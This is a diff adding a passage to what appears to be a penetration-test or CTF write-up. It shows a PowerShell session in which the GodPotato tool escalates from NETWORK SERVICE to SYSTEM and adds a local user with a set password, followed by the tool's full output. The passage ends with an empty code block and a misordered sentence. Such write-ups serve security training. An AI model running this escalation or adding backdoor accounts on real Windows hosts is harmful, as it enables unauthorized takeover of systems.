@@ -392,3 +392,41 @@ PS C:\ProgramData>
 
 I now have code execution as `nt authority\system`
 
+```python
+PS C:\ProgramData> .\GodPotato-NET4.exe -cmd 'net user ethan Password123! /add'
+.\GodPotato-NET4.exe -cmd 'net user ethan Password123! /add'
+[*] CombaseModule: 0x140735906840576
+[*] DispatchTable: 0x140735909560856
+[*] UseProtseqFunction: 0x140735908620336
+[*] UseProtseqFunctionParamCount: 6
+[*] HookRPC
+[*] Start PipeServer
+[*] Trigger RPCSS
+[*] CreateNamedPipe \\.\pipe\67ade214-b4ee-4773-9495-bfa5daf18447\pipe\epmapper
+[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046
+[*] DCOM obj IPID: 0000c402-0e68-ffff-1c25-ecc54d4e70b0
+[*] DCOM obj OXID: 0xed5dfcfa2a4c7c61
+[*] DCOM obj OID: 0x9ad2d1d6e5a17c12
+[*] DCOM obj Flags: 0x281
+[*] DCOM obj PublicRefs: 0x0
+[*] Marshal Object bytes len: 100
+[*] UnMarshal Object
+[*] Pipe Connected!
+[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE
+[*] CurrentsImpersonationLevel: Impersonation
+[*] Start Search System Token
+[*] PID : 1000 Token:0x732  User: NT AUTHORITY\SYSTEM ImpersonationLevel: Impersonation
+[*] Find System Token : True
+[*] UnmarshalObject: 0x80070776
+[*] CurrentUser: NT AUTHORITY\SYSTEM
+[*] process start with pid 3884
+The command completed successfully.
+
+PS C:\ProgramData>
+```
+
+Ill start by adding a new user
+
+```python
+
+```
